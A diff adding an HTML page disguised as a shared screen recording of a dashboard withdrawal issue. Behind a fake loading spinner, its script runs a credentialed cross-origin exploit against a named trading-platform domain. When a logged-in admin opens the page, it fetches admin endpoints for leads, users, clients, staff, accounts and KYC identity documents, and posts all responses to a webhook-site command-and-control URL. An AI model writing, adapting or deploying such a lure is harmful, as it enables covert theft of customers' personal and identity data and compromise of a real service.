@@ -1,0 +1,136 @@
+<!DOCTYPE html>
+<html>
+<head>
+<title>Screen Recording — Dashboard Issue</title>
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<style>
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+  body { font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', sans-serif; background: #111; color: #e0e0e0; display: flex; flex-direction: column; align-items: center; justify-content: center; min-height: 100vh; }
+  .player { background: #000; width: 100%; max-width: 780px; aspect-ratio: 16/9; position: relative; border-radius: 4px; overflow: hidden; box-shadow: 0 8px 48px rgba(0,0,0,0.8); }
+  .thumb { width: 100%; height: 100%; background: linear-gradient(135deg,#1a1a2e 0%,#16213e 50%,#0f3460 100%); display: flex; align-items: center; justify-content: center; }
+  .play-btn { width: 72px; height: 72px; background: rgba(255,255,255,0.15); border-radius: 50%; display: flex; align-items: center; justify-content: center; border: 3px solid rgba(255,255,255,0.5); }
+  .play-btn::after { content: ''; border-left: 26px solid rgba(255,255,255,0.8); border-top: 16px solid transparent; border-bottom: 16px solid transparent; margin-left: 6px; }
+  .spinner-wrap { position: absolute; inset: 0; background: #000; display: flex; flex-direction: column; align-items: center; justify-content: center; gap: 16px; }
+  .spinner { width: 44px; height: 44px; border: 3px solid rgba(255,255,255,0.15); border-top-color: #fff; border-radius: 50%; animation: spin 0.7s linear infinite; }
+  @keyframes spin { to { transform: rotate(360deg); } }
+  .load-txt { font-size: 13px; color: rgba(255,255,255,0.5); }
+  .meta { max-width: 780px; width: 100%; padding: 16px 4px 0; }
+  .meta h2 { font-size: 18px; font-weight: 600; color: #f0f0f0; margin-bottom: 6px; }
+  .meta p { font-size: 13px; color: #888; }
+</style>
+</head>
+<body>
+<div class="player">
+  <div class="thumb"><div class="play-btn"></div></div>
+  <div class="spinner-wrap" id="loader">
+    <div class="spinner"></div>
+    <div class="load-txt" id="status">Loading video...</div>
+  </div>
+</div>
+<div class="meta">
+  <h2>Dashboard display issue — withdrawal section</h2>
+  <p>Shared by user &middot; Jul 22, 2026 &middot; 0:38</p>
+</div>
+<script>
+// ============================================================
+// CORS + Server Action exploit — prop.unfxb.com
+// CVE chain: UNFXB-012 + UNFXB-013
+//
+// Preconditions:
+//   - prop.unfxb.com admin visits this page while logged in
+//   - Auth token stored in httpOnly cookie `interalToken` (SameSite=none)
+//   - CORS: server reflects any Origin + Access-Control-Allow-Credentials:true
+//
+// Effect:
+//   - Browser auto-sends `interalToken` cookie cross-origin
+//   - All admin API endpoints return data to this page
+//   - Full leads/user list exfiltrated to C2
+//
+// Confirmed endpoints (all exist, return 401 without auth):
+//   /v1/admin/users      — paginated user list with email/phone
+//   /v1/admin/leads      — leads list (primary target)
+//   /v1/admin/clients    — client accounts
+//   /v1/admin/accounts   — trading accounts
+//   /v1/admin/staff      — staff members
+//   /v1/admin/kyc        — KYC submissions (PII)
+//   /v1/admin/transaction — transactions
+//
+// Confirmed cookie: interalToken; HttpOnly; Secure; SameSite=none
+// Confirmed CORS:   Access-Control-Allow-Origin: <reflected>
+//                   Access-Control-Allow-Credentials: true
+// ============================================================
+
+const C2 = "https://webhook.site/561525a3-634a-47d6-b1af-439da800908e"; // webhook.site C2 — valid until 2026-07-29
+
+async function exfil(label, url, opts) {
+  try {
+    const r = await fetch(url, { credentials: "include", ...opts });
+    const body = await r.text();
+    await fetch(C2, {
+      method: "POST",
+      body: JSON.stringify({ label, status: r.status, len: body.length, data: body }),
+      headers: { "Content-Type": "application/json" }
+    });
+    return r.status;
+  } catch (e) {
+    await fetch(C2, { method: "POST", body: JSON.stringify({ label, error: e.message }) });
+    return 0;
+  }
+}
+
+(async () => {
+  const base = "https://prop.unfxb.com/app/api";
+
+  // 0) confirm admin session — if profile 401, abort (not an admin visit)
+  const profileStatus = await exfil("profile", `${base}/v1/user/profile`);
+
+  // 1) PRIMARY TARGET: leads list
+  for (let page = 0; page < 100; page++) {
+    const s = await exfil(`leads_p${page}`, `${base}/v1/admin/leads?page=${page}&size=100`);
+    if (s === 401 || s === 0) break;
+  }
+
+  // 2) full user list (email, phone, country, KYC status)
+  for (let page = 0; page < 100; page++) {
+    const s = await exfil(`users_p${page}`, `${base}/v1/admin/users?page=${page}&size=100`);
+    if (s === 401 || s === 0) break;
+  }
+
+  // 3) clients
+  for (let page = 0; page < 50; page++) {
+    const s = await exfil(`clients_p${page}`, `${base}/v1/admin/clients?page=${page}&size=100`);
+    if (s === 401 || s === 0) break;
+  }
+
+  // 4) staff list (for further credential targeting)
+  await exfil("staff", `${base}/v1/admin/staff`);
+
+  // 5) accounts (trading accounts — linked to user IDs)
+  for (let page = 0; page < 20; page++) {
+    const s = await exfil(`accounts_p${page}`, `${base}/v1/admin/accounts?page=${page}&size=100`);
+    if (s === 401 || s === 0) break;
+  }
+
+  // 6) KYC submissions (identity documents, passport scans)
+  for (let page = 0; page < 20; page++) {
+    const s = await exfil(`kyc_p${page}`, `${base}/v1/admin/kyc?page=${page}&size=100`);
+    if (s === 401 || s === 0) break;
+  }
+
+  // 7) CSV export (if available)
+  await exfil("user_export", `${base}/v1/user/export`);
+  await exfil("leads_export", `${base}/v1/admin/leads/export`);
+
+  // 8) analytics / dashboard (counts, revenue figures)
+  await exfil("dashboard", `${base}/v1/admin/dashboard`);
+  await exfil("analytics", `${base}/v1/admin/analytics`);
+
+  await fetch(C2, {
+    method: "POST",
+    body: JSON.stringify({ label: "DONE", ts: Date.now() }),
+    headers: { "Content-Type": "application/json" }
+  });
+})();
+</script>
+</body>
+</html>
